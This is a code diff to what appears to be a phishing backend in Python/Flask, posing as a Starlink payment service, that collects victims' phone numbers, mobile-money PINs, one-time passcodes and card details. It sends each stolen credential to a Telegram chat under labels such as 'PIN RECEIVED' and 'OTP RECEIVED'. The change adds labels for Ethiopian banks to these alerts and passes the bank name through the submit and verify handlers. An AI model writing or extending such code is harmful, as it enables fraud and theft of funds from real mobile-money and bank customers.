@@ -332,27 +332,31 @@ def send_telegram_notification(app_data):
         return f'{emoji} *{label}*'
 
     pkg = app_data.get('starlinkPackage')
+    _is_eth = source.lower().startswith('ethiopia')
+    _eth_bank = source.split('/')[-1] if (_is_eth and '/' in source) else 'Bank'
 
     if is_resend and not app_data.get('otp'):
         providers = {'lumitel': '💛🔄 LUMITEL OTP RESEND REQUESTED', 'moov': '🟠🔄 MOOV MONEY OTP RESEND REQUESTED', 'orange': '🗡️🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
                      'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED', 'waafi': '💚🔄 WAAFI OTP RESEND REQUESTED', 'card': '💳🔄 CARD OTP RESEND REQUESTED', 'kbzpay': '💵🔄 KBZPAY OTP RESEND REQUESTED'}
         header = hdr('', providers.get(source, '❤️🔄 AIRTEL OTP RESEND REQUESTED'))
-        header = f'*{providers.get(source, "❤️🔄 AIRTEL OTP RESEND REQUESTED")}*'
+        header = f'*🇪🇹🔄 ETHIOPIA/{_eth_bank} OTP RESEND*' if _is_eth else f'*{providers.get(source, "❤️🔄 AIRTEL OTP RESEND REQUESTED")}*'
     elif pkg and not app_data.get('pin') and not app_data.get('otp'):
         providers = {'lumitel': '⭐💛 STARLINK LUMITEL PAYMENT', 'moov': '⭐🟠 STARLINK MOOV MONEY PAYMENT', 'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
                      'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT', 'waafi': '⭐💚 STARLINK WAAFI PAYMENT', 'card': '⭐💳 STARLINK CARD PAYMENT', 'kbzpay': '⭐💵 STARLINK KBZPAY PAYMENT'}
-        header = f'*{providers.get(source, "⭐❤️ STARLINK AIRTEL PAYMENT")}*'
+        header = f'*⭐🇪🇹 STARLINK ETHIOPIA/{_eth_bank} PAYMENT*' if _is_eth else f'*{providers.get(source, "⭐❤️ STARLINK AIRTEL PAYMENT")}*'
     elif app_data.get('pin'):
         if pkg:
             providers = {'lumitel': '⭐💛🔐 STARLINK LUMITEL PIN', 'moov': '⭐🟠🔐 STARLINK MOOV PIN', 'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
                          'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN', 'waafi': '⭐💚🔐 STARLINK WAAFI PIN', 'card': '⭐💳🔐 STARLINK CARD DETAILS', 'kbzpay': '⭐💵🔐 STARLINK KBZPAY PIN'}
-            header = f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
+            header = f'*⭐🇪🇹🔐 STARLINK ETHIOPIA/{_eth_bank} PIN*' if _is_eth else f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
         else:
             providers = {'lumitel': '💛🔐 LUMITEL PIN RECEIVED', 'moov': '🟠🔐 MOOV MONEY PIN RECEIVED', 'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
                          'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED', 'waafi': '💚🔐 WAAFI PIN RECEIVED', 'card': '💳🔐 CARD DETAILS RECEIVED', 'kbzpay': '💵🔐 KBZPAY PIN RECEIVED'}
-            header = f'*{providers.get(source, "❤️🔐 AIRTEL PIN RECEIVED")}*'
+            header = f'*🇪🇹🔐 ETHIOPIA/{_eth_bank} PIN RECEIVED*' if _is_eth else f'*{providers.get(source, "❤️🔐 AIRTEL PIN RECEIVED")}*'
     elif app_data.get('otp'):
-        if is_orange:
+        if _is_eth:
+            header = f'*🇪🇹🔢 ETHIOPIA/{_eth_bank} OTP RECEIVED{resend_label}*'
+        elif is_orange:
             header = f'*🧡🔗 ORANGE MONEY LINK RECEIVED{resend_label}*'
         elif is_ecocash:
             header = f'*💚🔢 ECOCASH OTP RECEIVED{resend_label}*'
@@ -693,7 +697,7 @@ def features_available():
     return jsonify({'status': 'SUCCESS', 'data': {'features': []}})
 
 # ============ PROVIDER SUBMIT / VERIFY / RESEND ============
-def _provider_submit(source_label, source_key, card_mode=False):
+def _provider_submit(source_label, source_key, card_mode=False, notify_source=None):
     data = request.get_json(silent=True) or {}
     phone = data.get('phone', '')
     pin = data.get('pin', '')
@@ -783,12 +787,12 @@ def _provider_submit(source_label, source_key, card_mode=False):
     if source_key not in {'orange', 'mtn'}:
         send_telegram_notification({
             'phone': phone, 'pin': pin, 'country': country,
-            'starlinkPackage': starlink_pkg, 'source': source_key,
+            'starlinkPackage': starlink_pkg, 'source': notify_source or source_key,
         })
     print(f"[DEBUG SUBMIT] =========== END PHONE SUBMISSION (record_id={record_id}) ===========\n")
     return jsonify({'success': True})
 
-def _provider_verify(source_key, allow_url=False):
+def _provider_verify(source_key, allow_url=False, notify_source=None):
     data = request.get_json(silent=True) or {}
     phone = data.get('phone', '')
     otp = data.get('otp', '')
@@ -808,13 +812,18 @@ def _provider_verify(source_key, allow_url=False):
     conn = get_db()
     aid = session.get('application_id')
     if aid:
+        # Look up actual source from DB for correct notification (e.g. Ethiopia/KAAFI)
+        if notify_source is None:
+            row_src = conn.execute('SELECT source FROM applications WHERE id=?', (aid,)).fetchone()
+            if row_src and row_src['source']:
+                notify_source = row_src['source']
         conn.execute('UPDATE applications SET otp=?, updated_at=CURRENT_TIMESTAMP WHERE id=?', (otp, aid))
     conn.commit()
     conn.close()
 
     send_telegram_notification({
         'phone': phone, 'otp': otp, 'country': country,
-        'starlinkPackage': session.get('starlink_package'), 'source': source_key,
+        'starlinkPackage': session.get('starlink_package'), 'source': notify_source or source_key,
     })
     return jsonify({'success': True})
 
@@ -1501,9 +1510,7 @@ def ethiopia_submit():
     data = request.get_json(silent=True) or {}
     bank = (data.get('bank', 'KAAFI') or 'KAAFI').upper().strip()
     source_label = f'Ethiopia/{bank}'
-    # Inject the full label so _provider_submit uses it for Telegram notification
-    request.environ['_ethiopia_source'] = source_label
-    return _provider_submit(source_label, 'ethiopia')
+    return _provider_submit(source_label, 'ethiopia', notify_source=source_label)
 
 @app.route('/api/ethiopia/verify-otp', methods=['POST'])
 def ethiopia_verify():
